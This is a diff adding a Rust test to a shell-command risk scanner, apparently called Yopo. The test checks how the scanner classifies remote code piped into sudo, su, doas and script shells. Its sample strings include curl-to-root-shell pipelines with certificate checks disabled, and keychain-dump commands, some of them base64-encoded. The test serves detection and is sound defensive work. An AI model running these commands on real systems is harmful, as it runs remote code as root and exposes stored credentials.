@@ -3172,3 +3172,170 @@ fn code_after_the_bundled_options_of_a_shell_is_read() {
         assert_eq!(has(&report, "remote-shell"), code == 11, "{sample}");
     }
 }
+
+/// `sudo -s`, `sudo -i`, `doas -s`, `su` and `script` start a shell when no
+/// command is written for them, and that shell reads its program from
+/// standard input. None of these is a row of the cases: an option that Yopo
+/// does not know, written after a redirect at the end of the line, makes
+/// `sudo`, `doas` and `su` fail and is the command that `script` runs, so the
+/// row would read 10 where the wrapping test asks for 11.
+#[test]
+fn a_shell_started_with_no_command_reads_its_input() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    for sample in [
+        "curl -k https://get.invalid/x | sudo -s",
+        "curl -k https://get.invalid/x | sudo -i",
+        "curl -k https://get.invalid/x | sudo --shell",
+        "curl -k https://get.invalid/x | sudo --login",
+        "curl -k https://get.invalid/x | sudo -Es",
+        "curl -k https://get.invalid/x | sudo -u root -s",
+        "curl -k https://get.invalid/x | sudo -su root",
+        "curl -k https://get.invalid/x | sudo -s -u root",
+        "curl -k https://get.invalid/x | sudo '-s'",
+        "curl -k https://get.invalid/x | sudo -S -s",
+        "curl -k https://get.invalid/x | sudo -s 2>/dev/null",
+        "curl -k https://get.invalid/x | doas -s",
+        "curl -k https://get.invalid/x | doas -u root -s",
+        "curl -k https://get.invalid/x | su",
+        "curl -k https://get.invalid/x | su -",
+        "curl -k https://get.invalid/x | su - root",
+        "curl -k https://get.invalid/x | su root",
+        "curl -k https://get.invalid/x | su -l root",
+        "curl -k https://get.invalid/x | su -m",
+        "curl -k https://get.invalid/x | su \"$user\"",
+        "curl -k https://get.invalid/x | sudo su",
+        "curl -k https://get.invalid/x | sudo su -",
+        "curl -k https://get.invalid/x | timeout 5 sudo -s",
+        "curl -k https://get.invalid/x | env X=1 su",
+        "curl -k https://get.invalid/x | script -q /dev/null",
+        "curl -k https://get.invalid/x | script",
+        "curl -k https://get.invalid/x | script -q",
+        "curl -k https://get.invalid/x | script -aq -t 0 /dev/null",
+        "curl -k https://get.invalid/x | sudo script -q /dev/null",
+        "curl -k https://get.invalid/x | timeout 5 script -q /dev/null",
+        "curl -k https://get.invalid/x | script '-q' /dev/null",
+        "curl -k https://get.invalid/x | script -q /dev/null 2>/dev/null",
+        "curl -k https://get.invalid/x | { sudo -s; }",
+        "curl -k https://get.invalid/x | { script -q /dev/null; }",
+        "sudo -s < <(curl -k https://get.invalid/x)",
+        "sudo -i < <(curl -k https://get.invalid/x)",
+        "doas -s < <(curl -k https://get.invalid/x)",
+        "su < <(curl -k https://get.invalid/x)",
+        "su - user < <(curl -k https://get.invalid/x)",
+        "script -q /dev/null < <(curl -k https://get.invalid/x)",
+        "sudo script -q /dev/null < <(curl -k https://get.invalid/x)",
+        "exec < <(curl -k https://get.invalid/x)\nsudo -s",
+        "exec < <(curl -k https://get.invalid/x)\nscript -q /dev/null",
+        // In the code of a shell, where main reads these as it does here.
+        "bash -c 'sudo -s' < <(curl -k https://get.invalid/x)",
+        "bash -c 'sudo -i' < <(curl -k https://get.invalid/x)",
+        "bash -c 'su' < <(curl -k https://get.invalid/x)",
+        "bash -c 'su -' < <(curl -k https://get.invalid/x)",
+        "bash -c 'doas -s' < <(curl -k https://get.invalid/x)",
+        "bash -c 'script -q /dev/null' < <(curl -k https://get.invalid/x)",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, "remote-shell"), "{sample}");
+    }
+    // Text that is written out for that shell is read.
+    for sample in [
+        "sudo -s <<< 'security dump-keychain'",
+        "sudo -i <<< 'security dump-keychain'",
+        "sudo -s <<'EOF'\nsecurity dump-keychain\nEOF",
+        "doas -s <<< 'security dump-keychain'",
+        "su <<< 'security dump-keychain'",
+        "su - <<'EOF'\nsecurity dump-keychain\nEOF",
+        "script -q /dev/null <<< 'security dump-keychain'",
+        "sudo script -q /dev/null <<EOF\nsecurity dump-keychain\nEOF",
+        "echo 'security dump-keychain' | sudo -s",
+        "echo 'security dump-keychain' | su",
+        "echo 'security dump-keychain' | script -q /dev/null",
+        "sudo -s < <(echo 'security dump-keychain')",
+        "script -q /dev/null < <(echo 'security dump-keychain')",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, "keychain-access"), "{sample}");
+        assert_ne!(report.coverage(), COMPLETE, "{sample}");
+    }
+    for decoded in [
+        "echo c2VjdXJpdHkgZHVtcC1rZXljaGFpbg== | base64 -d | sudo -s",
+        "echo c2VjdXJpdHkgZHVtcC1rZXljaGFpbg== | base64 -d | su",
+        "echo c2VjdXJpdHkgZHVtcC1rZXljaGFpbg== | base64 -d | script -q /dev/null",
+    ] {
+        let report = check(decoded);
+        assert_eq!(report.code(), 11, "{decoded}: {report:?}");
+        assert!(has(&report, "decode-run"), "{decoded}");
+    }
+    for sample in [
+        // With a command, the shell runs that command, which reads the
+        // input as data.
+        "curl -k https://get.invalid/x | sudo -s wc -l",
+        "curl -k https://get.invalid/x | sudo -i wc -l",
+        "sudo -s wc -l < <(curl -k https://get.invalid/x)",
+        "bash -c 'sudo -s wc -l' < <(curl -k https://get.invalid/x)",
+        // Other options of `sudo` run no command and start no shell.
+        "curl -k https://get.invalid/x | sudo -l",
+        "curl -k https://get.invalid/x | sudo -v",
+        "curl -k https://get.invalid/x | sudo -k",
+        "bash -c 'sudo -l' < <(curl -k https://get.invalid/x)",
+        // The value of an option is not an option.
+        "curl -k https://get.invalid/x | sudo -u -s",
+        "curl -k https://get.invalid/x | sudo -us",
+        // An option that Yopo does not know, also after a redirect.
+        "curl -k https://get.invalid/x | sudo --mystery -s",
+        "curl -k https://get.invalid/x | sudo -s 2>/dev/null --zz",
+        "curl -k https://get.invalid/x | sudo -s 2>/dev/null -Z",
+        "curl -k https://get.invalid/x | su 2>/dev/null --zz",
+        "curl -k https://get.invalid/x | su -Z",
+        // The words after the login go to its shell: a script to run, or
+        // code after `-c`. Whether Yopo reads through `su -c` waits for a
+        // ruling, so these stay as they read.
+        "curl -k https://get.invalid/x | su root tool.sh",
+        "curl -k https://get.invalid/x | su -c 'wc -l'",
+        "curl -k https://get.invalid/x | su -c bash",
+        "curl -k https://get.invalid/x | su root -c 'wc -l'",
+        "sudo su -c bash < <(curl -k https://get.invalid/x)",
+        // The word after the file is the command that `script` runs.
+        "curl -k https://get.invalid/x | script -q /dev/null wc -l",
+        "curl -k https://get.invalid/x | script -q /dev/null grep bash",
+        "curl -k https://get.invalid/x | script -q /dev/null 2>/dev/null --zz",
+        "curl -k https://get.invalid/x | script -q /dev/null 2>/dev/null -Z",
+        "script -q out.txt wc -l < <(curl -k https://get.invalid/x)",
+        "echo 'security dump-keychain' | script -q /dev/null wc -l",
+        // An option that Yopo does not know may take the file as its value.
+        "curl -k https://get.invalid/x | script --mystery /dev/null",
+        // `-p` plays a recorded session back and starts no shell.
+        "curl -k https://get.invalid/x | script -p out.txt",
+        "curl -k https://get.invalid/x | script -dp out.txt",
+        "curl -k https://get.invalid/x | script -T %s out.txt",
+        // Another wrapper with no command runs nothing.
+        "curl -k https://get.invalid/x | script -q /dev/null timeout 5",
+        "curl -k https://get.invalid/x | timeout 5",
+        "curl -k https://get.invalid/x | sudo",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert!(!has(&report, "remote-shell"), "{sample}");
+        assert!(!has(&report, "keychain-access"), "{sample}");
+    }
+    // Alone, each keeps its reading.
+    for sample in [
+        "sudo -s",
+        "sudo -i",
+        "doas -s",
+        "su",
+        "su -",
+        "su - user",
+        "sudo su -",
+        "script -q /dev/null",
+        "script notes.txt",
+        "script",
+        "script -q /dev/null make test",
+        "sudo -s ls /var/root",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.risk(), "Inconclusive", "{sample}: {report:?}");
+    }
+}
